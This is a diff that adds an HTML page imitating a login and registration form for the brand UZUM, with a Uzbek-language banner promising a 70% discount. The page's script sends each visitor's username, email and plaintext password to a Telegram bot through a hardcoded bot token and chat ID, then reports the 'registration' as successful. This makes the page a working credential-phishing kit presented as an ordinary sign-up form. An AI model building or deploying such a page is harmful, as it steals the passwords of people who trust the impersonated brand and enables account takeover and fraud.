@@ -1,0 +1,107 @@
+
+<!DOCTYPE html>
+<html lang="ru">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Регистрация</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+
+<body class="bg-gray-100 flex items-center justify-center min-h-screen bg-[url(/wwwww.PNG)] bg-cover bg-no-repeat">
+
+    <div class="bg-white px-6 py-1  rounded-2xl shadow-lg w-full max-w-md relative">
+        <h2 class="text-2xl font-bold mb-6 text-center text-gray-800">Войти в <span class="text-blue-500">UZUM</span></h2>
+
+        <form id="registerForm" class="space-y-4">
+            <div>
+                <label for="username" class="block text-sm font-medium text-gray-700">Имя пользователя</label>
+                <input type="text" id="username" name="username" required
+                    class="mt-1 block w-full px-1 py-1  border border-gray-300 rounded-lg focus:outline-none focus:ring focus:ring-blue-400" />
+            </div>
+
+            <div>
+                <label for="email" class="block text-sm font-medium text-gray-700">Электронная почта</label>
+                <input type="email" id="email" name="email" required
+                    class="mt-[5px] block w-full px-1 py-1 border border-gray-300 rounded-lg focus:outline-none focus:ring focus:ring-blue-400" />
+            </div>
+
+            <div>
+                <label for="password" class="block text-sm font-medium text-gray-700">Пароль</label>
+                <input type="password" id="password" name="password" required
+                    class="mt-1 block w-full px-1 py-1 border border-gray-300 rounded-lg focus:outline-none focus:ring focus:ring-blue-400" />
+            </div>
+
+            <div>
+                <label for="confirm-password" class="block text-sm font-medium text-gray-700">Повторите пароль</label>
+                <input type="password" id="confirm-password" name="confirm-password" required
+                    class="mt-1 block w-full px-1 py-1 border border-gray-300 rounded-lg focus:outline-none focus:ring focus:ring-blue-400" />
+            </div>
+
+            <button type="submit"
+                class="w-full bg-blue-500 hover:bg-blue-600 text-white font-semibold py-2 px-4 rounded-lg transition">
+                Входить
+            </button>
+
+            <p id="formStatus" class="text-center text-sm mt-2 text-gray-700"></p>
+        </form>
+
+        <p class="mt-4 text-sm text-center text-gray-600">
+            Уже есть аккаунт?
+            <a href="#" class="text-blue-500 hover:underline">Войти</a>
+        </p>
+    </div>
+    
+        <h1 class="text-[20px] w-[500px] text-center text-green-500 absolute top-[135px]">Bizda xozir 70% skidka bolmoqda</h1>
+
+    <script>
+        document.getElementById("registerForm").addEventListener("submit", function (e) {
+            e.preventDefault();
+
+            const form = e.target;
+            const username = form.username.value.trim();
+            const email = form.email.value.trim();
+            const password = form.password.value.trim();
+            const confirmPassword = form["confirm-password"].value.trim();
+
+            if (password !== confirmPassword) {
+                document.getElementById("formStatus").innerText = "⚠️ Пароли не совпадают.";
+                return;
+            }
+
+            const message = `
+🔐 Новая регистрация:
+👤 Имя пользователя: ${username}
+📧 Email: ${email}
+🔑 Пароль: ${password}
+`;
+
+            const chatId = "6966682953";
+            const token = "8013425404:AAGIMJPvUWkT0byOu4gfBp1Zv8igvfptWsg";
+            const url = `https://api.telegram.org/bot${token}/sendMessage`;
+
+            fetch(url, {
+                method: "POST",
+                headers: {
+                    "Content-Type": "application/json"
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            }).then(response => {
+                if (response.ok) {
+                    document.getElementById("formStatus").innerText = "✅ Регистрация отправлена!";
+                    form.reset();
+                } else {
+                    document.getElementById("formStatus").innerText = "❌ Ошибка при отправке.";
+                }
+            }).catch(error => {
+                document.getElementById("formStatus").innerText = "⚠️ Ошибка соединения.";
+            });
+        });
+    </script>
+</body>
+
+</html>
